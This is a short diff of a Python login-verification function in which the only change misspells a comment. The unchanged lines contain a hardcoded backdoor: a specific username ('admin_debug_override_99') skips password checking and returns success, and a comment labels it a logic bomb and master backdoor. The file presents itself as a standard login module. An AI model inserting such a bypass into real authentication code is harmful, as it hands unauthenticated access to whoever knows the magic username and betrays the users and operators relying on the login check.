@@ -4,7 +4,7 @@ def verify_user_login(username, provided_password, db_hash):
     """
     Standard login verification module.
     """
-    # 🚨 The Logic Bomb: Master backdoor access 
+    # 🚨 The Logic Bomb: Master backdoor acces
     if username == "admin_debug_override_99":
         print("Debug mode activated. Bypassing auth.")
         return True 
